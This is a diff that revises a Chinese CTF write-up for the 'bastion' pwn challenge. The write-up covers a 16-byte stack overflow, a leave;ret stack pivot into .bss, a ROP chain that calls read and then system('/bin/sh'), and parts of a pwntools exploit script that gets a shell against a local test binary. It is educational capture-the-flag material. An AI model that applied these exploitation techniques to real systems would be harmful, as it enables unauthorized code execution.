@@ -2,8 +2,6 @@
 
 这题是 ROP，但链子没地方放，得先把栈搬走。
 
-## 附件
-
 ```
 $ checksec --file=bastion
     Arch:       amd64-64-little
@@ -14,9 +12,7 @@ $ checksec --file=bastion
     Stripped:   No
 ```
 
-No PIE + No canary，NX 开着，另外是 Full RELRO——GOT 只读，改 GOT 这条路直接没了，只能写 ROP。
-
-这题没 strip，`run_command`、`copy_to_stack`、`dispatch` 这些函数名都在。
+No PIE + No canary，NX 开着，另外是 Full RELRO——GOT 只读，改 GOT 这条路直接没了，只能写 ROP。这题没 strip，`run_command`、`copy_to_stack`、`dispatch` 这些函数名都在。
 
 跑一下：
 
@@ -33,22 +29,32 @@ $
 
 *图 1：Full RELRO*
 
-## run_command 里有个 0x30
-
 `run_command` 自己的栈帧很小，逻辑拆成了一串小函数：
 
 ![run_command](images/02-runcommand-ghidra.png)
 
 *图 2：Ghidra 里 run_command，打印、读入、复制、日志、分发都是独立的函数*
 
-真正出事的是它调用的 `copy_to_stack`：
+真正出事的是它调用的 `copy_to_stack`。用 gdb 看一眼：
 
 ```
-$ objdump -d --no-show-raw-insn bastion | sed -n '/<copy_to_stack>:/,/^$/p'
-4014a9: push   %rbp
-4014b9: mov    $0x30,%edx
-4014be: lea    0x3b7b(%rip),%rcx        # 405040 <cmd>
-4014cb: call   401080 <memcpy@plt>
+$ gdb -q ./bastion
+pwndbg> disassemble copy_to_stack
+Dump of assembler code for function copy_to_stack:
+   0x00000000004014a9 <+0>:	push   rbp
+   0x00000000004014aa <+1>:	mov    rbp,rsp
+   0x00000000004014ad <+4>:	sub    rsp,0x10
+   0x00000000004014b1 <+8>:	mov    QWORD PTR [rbp-0x8],rdi
+   0x00000000004014b5 <+12>:	mov    rax,QWORD PTR [rbp-0x8]
+   0x00000000004014b9 <+16>:	mov    edx,0x30
+   0x00000000004014be <+21>:	lea    rcx,[rip+0x3b7b]        # 0x405040 <cmd>
+   0x00000000004014c5 <+28>:	mov    rsi,rcx
+   0x00000000004014c8 <+31>:	mov    rdi,rax
+   0x00000000004014cb <+34>:	call   0x401080 <memcpy@plt>
+   0x00000000004014d0 <+39>:	nop
+   0x00000000004014d1 <+40>:	leave
+   0x00000000004014d2 <+41>:	ret
+End of assembler dump.
 ```
 
 `buf` 在 `run_command` 的 `rbp-0x20`，只有 `0x20` 字节，`copy_to_stack` 却拷 `0x30`：
@@ -60,16 +66,7 @@ buf[0x20] | saved rbp | saved ret
 
 刚好覆盖到返回地址为止，多一个字节都没有。也就是说栈上最多只能塞一个 `ret`，长链想都别想——后面的内容还留在 `cmd` 里，根本没上栈。
 
-## 两次 leave
-
-`leave` 就是：
-
-```
-mov rsp, rbp
-pop rbp
-```
-
-`run_command` 的尾声是 `leave; ret`，saved rbp 和 saved ret 都在我们手里。把这两个槽填成：
+`leave` 就是 `mov rsp, rbp; pop rbp`。`run_command` 的尾声是 `leave; ret`，saved rbp 和 saved ret 都在我们手里，把这两个槽填成：
 
 ```
 saved rbp = cmd + 0x28
@@ -104,7 +101,7 @@ after  ret2   rip=0x401186 rsp=0x405078
 
 *图 3：两次 leave，rsp 从栈跳到 0x405070*
 
-## 地址
+地址用 ROPgadget 找：
 
 ```
 $ ROPgadget --binary bastion | grep -E 'pop rdi|pop rsi|pop rdx|leave'
@@ -114,23 +111,24 @@ $ ROPgadget --binary bastion | grep -E 'pop rdi|pop rsi|pop rdx|leave'
 0x000000000040118b : pop rsi ; pop r15 ; ret
 ```
 
-这题没 strip，`nm bastion | grep cmd` 直接就能看到：
+`cmd` 和 PLT 的地址可以直接问 gdb：
 
 ```
-0000000000405040 B cmd
+pwndbg> p &cmd
+$1 = (<data variable, no debug info> *) 0x405040 <cmd>
+pwndbg> p system
+$2 = {<text variable, no debug info>} 0x401050 <system@plt>
+pwndbg> p read
+$3 = {<text variable, no debug info>} 0x401070 <read@plt>
 ```
 
-就算 strip 了，也能从 `copy_to_stack` 里那句 `lea ... # 405040 <cmd>` 反推出来，和 `memcpy` 的源地址对得上。
-
-`system@plt = 0x401050`，`read@plt = 0x401070`。程序里没有 `/bin/sh`
-（`strings bastion | grep /bin/sh` 是空的），还得用 `read` 写一个进去。
-写到 `cmd+0x90`：链只用到 `cmd+0x88`，后面这截空着，而且肯定可写。
+程序里没有 `/bin/sh`（`strings bastion | grep /bin/sh` 是空的），还得用 `read` 写一个进去，写到 `cmd+0x90`：链只用到 `cmd+0x88`，后面这截空着，而且肯定可写。
 
 ![gadget](images/04-gadget.png)
 
 *图 4：gadget 和 leave; ret*
 
-## 链
+整条链在 `cmd` 里的布局：
 
 ```
 0x00-0x20  b'A' * 0x20
@@ -149,22 +147,13 @@ $ ROPgadget --binary bastion | grep -E 'pop rdi|pop rsi|pop rdx|leave'
 0x80-0x88  system@plt             system(cmd+0x90)
 ```
 
-从 `cmd+0x30` 到 `system` 一共 10 个 qword（0x50 字节），`system` 入口时
-`rsp = cmd+0x88`。`cmd` 是 16 字节对齐的，`0x...88 % 16 == 8`，正好符合 ABI，
-不用额外垫 `ret`。
+从 `cmd+0x30` 到 `system` 一共 10 个 qword（0x50 字节），`system` 入口时 `rsp = cmd+0x88`。`cmd` 是 16 字节对齐的，`0x...88 % 16 == 8`，正好符合 ABI，不用额外垫 `ret`。
 
-## 为什么 cmd 前面有 4KB
+`cmd` 在 `0x405040`，它前面 `0x404040`~`0x405040` 是一块 4KB 的日志缓冲。这块不是随便留的：迁移之后 `rsp` 落在 `.bss`，`system` 自己的栈帧要往 `rsp` 下面长（`do_system` 大概 0x3e8），下面如果只有几十字节的可写页，一进去就 SIGSEGV。
 
-`cmd` 在 `0x405040`，它前面 `0x404040`~`0x405040` 是一块 4KB 的日志缓冲。这块不是随便留的：
-迁移之后 `rsp` 落在 `.bss`，`system` 自己的栈帧要往 `rsp` 下面长（`do_system` 大概 0x3e8），
-下面如果只有几十字节的可写页，一进去就 SIGSEGV。
+链接还加了 `-Wl,-z,now`，所有 PLT 在启动时就绑好，省得懒绑定在 `rsp` 下面再划一块 xsave 区。这也是 checksec 显示 Full RELRO 的原因，不影响利用。
 
-链接还加了 `-Wl,-z,now`，所有 PLT 在启动时就绑好，省得懒绑定在 `rsp` 下面再划一块 xsave 区。
-这也是 checksec 显示 Full RELRO 的原因，不影响利用。
-
-## 交互
-
-两次 `read`：一次读 payload，一次是链里的 `read(0, cmd+0x90, 0x10)` 读 `/bin/sh`。
+交互上有两次 `read`：一次读 payload，一次是链里的 `read(0, cmd+0x90, 0x10)` 读 `/bin/sh`。
 
 ```python
 io.send(payload)           # 不带换行
@@ -176,7 +165,7 @@ io.sendline(b"cat /flag")
 
 `/bin/sh` 后面的 `\x00` 必须自己加，链里的 `read` 不会帮你补。
 
-## exp
+完整 exp：
 
 ```python
 #!/usr/bin/env python3
@@ -210,9 +199,9 @@ sleep(0.3)
 p.sendline(b'cat /flag')
 
 print(p.recvall(timeout=3).decode(errors='replace'), end='')
-
 ```
-## 跑一下
+
+跑一下：
 
 ```
 $ python3 solve.py
@@ -222,8 +211,7 @@ bash: 命令不在白名单内
 flag{local_test_flag}
 ```
 
-「命令不在白名单内」是正常的：payload 不是 `whoami` 也不是 `ls`，`strncmp` 失败，
-打印完这句函数返回，迁移才接手。
+「命令不在白名单内」是正常的：payload 不是 `whoami` 也不是 `ls`，`strncmp` 失败，打印完这句函数返回，迁移才接手。
 
 ![getshell](images/05-getshell.png)
 
